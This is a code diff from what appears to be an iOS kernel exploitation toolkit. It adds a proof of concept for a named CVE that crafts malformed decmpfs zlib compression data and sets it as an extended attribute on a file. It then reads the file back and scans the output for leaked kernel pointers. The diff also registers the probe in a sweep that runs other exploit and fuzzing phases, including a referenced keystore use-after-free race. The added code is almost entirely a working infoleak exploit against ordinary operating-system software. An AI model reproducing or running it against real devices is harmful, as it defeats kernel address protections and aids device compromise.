@@ -5308,6 +5308,121 @@ static void ave_alpha_probe(void)
     log_line("[i] avealpha: done\n");
 }
 
+// ===== CVE-2026-113910: decmpfs type-4 zlib under-produce KVA leak =====
+// Kernel-side AppleFSCompressionTypeZlib chunk decompression: chunk
+// produces fewer bytes than table promises -> unwritten page tails =
+// stale kernel heap handed to reader. PROVEN fix in 27.2 (182.40.4),
+// likely live on 18.7.8. Port of Cinder27 CVE-2026-113910.c.
+// No panic risk - pure infoleak.
+typedef struct { uint8_t *d; size_t n, cap; } dz_buf;
+static void dz_need(dz_buf *b, size_t e)
+{
+    if (b->n + e > b->cap) {
+        b->cap = (b->n + e) * 2 + 64;
+        b->d = realloc(b->d, b->cap);
+    }
+}
+static void dz_put(dz_buf *b, uint8_t v) { dz_need(b,1); b->d[b->n++]=v; }
+static void dz_cat(dz_buf *b, const void *p, size_t n)
+{ dz_need(b,n); memcpy(b->d+b->n,p,n); b->n+=n; }
+static void dz_rep(dz_buf *b, uint8_t v, size_t n)
+{ dz_need(b,n); memset(b->d+b->n,v,n); b->n+=n; }
+static void dz_le16(dz_buf *b, uint16_t v){dz_put(b,v&0xff);dz_put(b,v>>8);}
+static void dz_le32(dz_buf *b, uint32_t v)
+{dz_put(b,v&0xff);dz_put(b,(v>>8)&0xff);dz_put(b,(v>>16)&0xff);dz_put(b,(v>>24)&0xff);}
+static void dz_le64(dz_buf *b, uint64_t v)
+{for(int i=0;i<8;i++)dz_put(b,(v>>(8*i))&0xff);}
+static void dz_be32(dz_buf *b, uint32_t v)
+{dz_put(b,v>>24);dz_put(b,(v>>16)&0xff);dz_put(b,(v>>8)&0xff);dz_put(b,v&0xff);}
+
+static uint32_t dz_adler(const uint8_t *p, size_t n)
+{
+    uint32_t a=1,b=0;
+    for(size_t i=0;i<n;i++){a=(a+p[i])%65521;b=(b+a)%65521;}
+    return (b<<16)|a;
+}
+
+static dz_buf dz_chunked(size_t unc, int chunks, size_t produce)
+{
+    dz_buf out={0};
+    dz_le32(&out,0x636D7066); dz_le32(&out,4); dz_le64(&out,unc);
+    dz_buf payload={0}; dz_rep(&payload,0x41,produce);
+    dz_buf z={0}; dz_put(&z,0x78); dz_put(&z,0x01);
+    size_t off=0;
+    if(payload.n==0) dz_cat(&z,"\x01\x00\x00\xFF\xFF",5);
+    while(off<payload.n){
+        size_t take=payload.n-off<65535?payload.n-off:65535;
+        dz_put(&z,off+take>=payload.n?0x01:0x00);
+        dz_le16(&z,(uint16_t)take); dz_le16(&z,(uint16_t)~take);
+        dz_cat(&z,payload.d+off,take); off+=take;
+    }
+    dz_be32(&z,dz_adler(payload.d,payload.n));
+    uint32_t offsets[16]; uint32_t run=0;
+    for(int i=0;i<chunks;i++){offsets[i]=run;run+=(uint32_t)(1+z.n);}
+    offsets[chunks]=run;
+    for(int i=0;i<=chunks;i++) dz_le32(&out,offsets[i]);
+    for(int i=0;i<chunks;i++){dz_put(&out,0x00);dz_cat(&out,z.d,z.n);}
+    free(payload.d); free(z.d);
+    return out;
+}
+
+static void decmpfs_zlib_probe(void)
+{
+    log_line("[i] dz: CVE-2026-113910 decmpfs zlib under-produce start\n");
+    char path[512];
+    snprintf(path,sizeof(path),"%s/dz_probe.bin",
+             NSTemporaryDirectory().UTF8String);
+    static const struct { int chunks; size_t produce; } cfgs[] = {
+        {4,65536},{4,4096},{8,1024},{2,1},{16,256}
+    };
+    int total_hits=0;
+    for(int c=0;c<5;c++){
+        size_t unc=(size_t)cfgs[c].chunks*65536;
+        unlink(path);
+        int fd=open(path,O_WRONLY|O_CREAT,0644);
+        if(fd>=0){
+            uint8_t z[4096]; memset(z,0x41,sizeof z);
+            size_t left=unc<64?64:unc;
+            while(left>0){size_t t=left<sizeof z?left:sizeof z;
+                if(write(fd,z,t)!=(ssize_t)t)break; left-=t;}
+            close(fd);
+        }
+        dz_buf p=dz_chunked(unc,cfgs[c].chunks,cfgs[c].produce);
+        if(setxattr(path,"com.apple.decmpfs",p.d,p.n,0,0)!=0){
+            sum_line("dz: setxattr fail cfg%d errno=%d",c,errno);
+            free(p.d); continue;
+        }
+        FILE *f=fopen(path,"rb");
+        long rb=0,hits=0;
+        if(f){
+            uint8_t chunk[65536]; size_t got;
+            // stream-scan for kptrs (don't buffer whole file)
+            long pos=0;
+            while((got=fread(chunk,1,sizeof chunk,f))>0){
+                rb+=got;
+                for(size_t i=0;i+8<=got;i+=8){
+                    uint64_t v; memcpy(&v,chunk+i,8);
+                    if(v>=0xFFFFFFE000000000ULL){
+                        hits++;
+                        if(hits<=4)
+                            log_line("[!] dz: kptr %#llx @%ld cfg%d\n",
+                                (unsigned long long)v,pos+(long)i,c);
+                    }
+                }
+                pos+=got;
+            }
+            fclose(f);
+        }
+        total_hits+=hits;
+        sum_line("dz: cfg%d chunks=%d produce=%zu read=%ldB hits=%ld",
+                 c,cfgs[c].chunks,cfgs[c].produce,rb,hits);
+        free(p.d);
+    }
+    unlink(path);
+    sum_line("dz: done total_kptr_hits=%d - PANIC=unlikely",total_hits);
+    log_line("[i] dz: done hits=%d\n",total_hits);
+}
+
 // ===== CVE-2026-20637: AppleSEPKeyStore open/close UAF race =====
 // 0xjohnnydev public PoC: IOCommandGate UAF via open/close race.
 // 8 caller threads hammer sel0-15 while 4 closers IOServiceClose and
@@ -6074,6 +6189,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(decmpfs_rsrc_fuzz3); // rsrcfz v3: abyss-baseline + single mutations
         SWEEP_PHASE(decmpfs_rsrc_fuzz4); // rsrcfz v4: decode-path fuzz on working baseline
         SWEEP_PHASE(decmpfs_rsrc_fuzz5); // rsrcfz v5: amplify chunk512 decode leak
+        SWEEP_PHASE(decmpfs_zlib_probe); // 113910 type-4 zlib under-produce KVA leak
         SWEEP_PHASE(svc_selmap_fuzz);   // generic selmap over all OPEN services
         // keystore_probe dropped - sel0/1 are ping selectors, dead end
         // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
